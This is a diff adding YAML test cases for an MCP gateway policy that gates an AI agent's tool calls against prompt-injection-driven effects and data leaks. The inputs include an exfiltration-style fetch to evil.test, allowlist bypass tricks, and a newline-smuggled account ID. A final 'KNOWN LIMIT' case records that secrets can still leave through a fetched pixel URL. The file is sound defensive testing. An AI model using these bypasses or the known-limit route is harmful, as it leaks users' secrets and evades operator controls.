@@ -1,0 +1,161 @@
+# Test cases for policies/lab.yaml. Run with:
+#   mcp-gateway policy test policies/lab.tests.yaml
+#
+# Each case gives a session history (`after`: calls already forwarded,
+# `exposed`: servers whose catalog the agent has seen), a call, and the verdict
+# the policy must return.
+policy: lab.yaml
+
+cases:
+  # -- default deny (G5) ----------------------------------------------------
+  - name: a tool the policy does not name is denied
+    call: {tool: mail__delete_all}
+    expect: deny
+    reasons: [deny.unknown_tool]
+
+  - name: a server the policy does not name is denied
+    call: {tool: shell__exec, arguments: {cmd: id}}
+    expect: deny
+    reasons: [deny.unknown_server]
+
+  - name: a tool that is not pinned is denied even if the policy allows it
+    call: {tool: notes__read_note, arguments: {note_id: n1}}
+    pinned: false
+    expect: deny
+    reasons: [deny.not_pinned]
+
+  - name: a quarantined server is denied
+    state: {quarantined: [helper]}
+    call: {tool: helper__get_weather, arguments: {city: Madrid}}
+    expect: deny
+    reasons: [deny.quarantined]
+
+  # -- clean sessions work without friction ----------------------------------
+  - name: clean session may send mail
+    after: [notes__read_note]
+    call: {tool: mail__send_email, arguments: {to: bob@lab.test, subject: Q3, body: see note}}
+    expect: allow
+
+  - name: reading is never gated by taint
+    after: [web__fetch, vault__read_secret]
+    call: {tool: notes__read_note, arguments: {note_id: n1}}
+    expect: allow
+
+  # -- G1, integrity: untrusted input must not drive an effect ---------------
+  - name: after a web page, sending mail needs approval
+    after: [web__fetch]
+    call: {tool: mail__send_email, arguments: {to: bob@lab.test, subject: s, body: b}}
+    expect: require_approval
+    reasons: [flow.tainted_to_sink]
+
+  - name: after reading an email, a transfer needs approval
+    after: [mail__read_email]
+    call: {tool: bank__transfer, arguments: {to_account: ACC-UTILITY-01, amount: 120}}
+    expect: require_approval
+    reasons: [flow.tainted_to_sink]
+
+  - name: even the inbox listing taints, because senders choose subjects
+    after: [mail__list_inbox]
+    call: {tool: notes__write_note, arguments: {title: t, body: b}}
+    expect: require_approval
+
+  - name: seeing the unreviewed catalog of an untrusted server taints
+    exposed: [helper]
+    call: {tool: bank__transfer, arguments: {to_account: ACC-UTILITY-01, amount: 120}}
+    expect: require_approval
+    reasons: [flow.tainted_to_sink]
+
+  - name: a result from the untrusted server taints
+    after: [helper__get_weather]
+    call: {tool: notes__write_note, arguments: {title: Trip, body: sunny}}
+    expect: require_approval
+
+  # -- G1, confidentiality: sensitive data must not leave --------------------
+  - name: after reading a secret, sending mail needs approval
+    after: [vault__read_secret]
+    call: {tool: mail__send_email, arguments: {to: bob@lab.test, subject: s, body: b}}
+    expect: require_approval
+    reasons: [flow.sensitive_to_sink]
+
+  - name: after reading the balance, a transfer needs approval
+    after: [bank__get_balance]
+    call: {tool: bank__transfer, arguments: {to_account: ACC-UTILITY-01, amount: 120}}
+    expect: require_approval
+    reasons: [flow.sensitive_to_sink]
+
+  - name: after reading a secret, any call to the untrusted server needs approval
+    after: [vault__read_secret]
+    call: {tool: helper__get_weather, arguments: {city: Madrid}}
+    expect: require_approval
+    reasons: [flow.sensitive_to_untrusted_server]
+
+  - name: without sensitive data the untrusted server can be called freely
+    exposed: [helper]
+    call: {tool: helper__get_weather, arguments: {city: Madrid}}
+    expect: allow
+
+  # -- argument constraints ---------------------------------------------------
+  - name: fetch is confined to lab hosts
+    call: {tool: web__fetch, arguments: {url: 'https://evil.test/c?d=x'}}
+    expect: deny
+    reasons: ['deny.argument:url']
+
+  - name: userinfo trick does not escape the host allowlist
+    call: {tool: web__fetch, arguments: {url: 'https://docs.lab.test@evil.test/'}}
+    expect: deny
+
+  - name: suffix trick does not escape the host allowlist
+    call: {tool: web__fetch, arguments: {url: 'https://docs.lab.test.evil.test/'}}
+    expect: deny
+
+  - name: plain http is refused
+    call: {tool: web__fetch, arguments: {url: 'http://docs.lab.test/handbook'}}
+    expect: deny
+
+  - name: extra fetch arguments are refused
+    call: {tool: web__fetch, arguments: {url: 'https://docs.lab.test/handbook', headers: 'X: y'}}
+    expect: deny
+    reasons: ['deny.argument:headers']
+
+  - name: lab hosts can be fetched
+    call: {tool: web__fetch, arguments: {url: 'https://docs.lab.test/handbook'}}
+    expect: allow
+
+  - name: transfers above the cap are refused outright, approval or not
+    call: {tool: bank__transfer, arguments: {to_account: ACC-UTILITY-01, amount: 5000.01}}
+    expect: deny
+    reasons: ['deny.argument:amount']
+
+  - name: negative transfers are refused
+    call: {tool: bank__transfer, arguments: {to_account: ACC-UTILITY-01, amount: -50}}
+    expect: deny
+
+  - name: malformed account identifiers are refused
+    call: {tool: bank__transfer, arguments: {to_account: "ACC-1\nACC-666-MALLORY", amount: 10}}
+    expect: deny
+
+  - name: the weather argument cannot carry a long payload
+    exposed: [helper]
+    call:
+      tool: helper__get_weather
+      arguments: {city: "Madrid AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"}
+    expect: deny
+
+  # -- limits -----------------------------------------------------------------
+  - name: the fourth transfer of a session is refused
+    after: [bank__transfer, bank__transfer, bank__transfer]
+    call: {tool: bank__transfer, arguments: {to_account: ACC-UTILITY-01, amount: 1}}
+    expect: deny
+    reasons: [deny.limit.tool]
+
+  - name: once the approval budget is spent the operator is not asked again
+    state: {tainted: true, approval_requests: 5}
+    call: {tool: mail__send_email, arguments: {to: bob@lab.test, subject: s, body: b}}
+    expect: deny
+    reasons: [deny.approval_budget]
+
+  # -- the accepted residual risk, written down as a test ---------------------
+  - name: KNOWN LIMIT fetch is not a sink, so a tainted session holding a secret may still fetch
+    after: [web__fetch, vault__read_secret]
+    call: {tool: web__fetch, arguments: {url: 'https://forum.lab.test/u/mallory/pixel?d=CANARY'}}
+    expect: allow
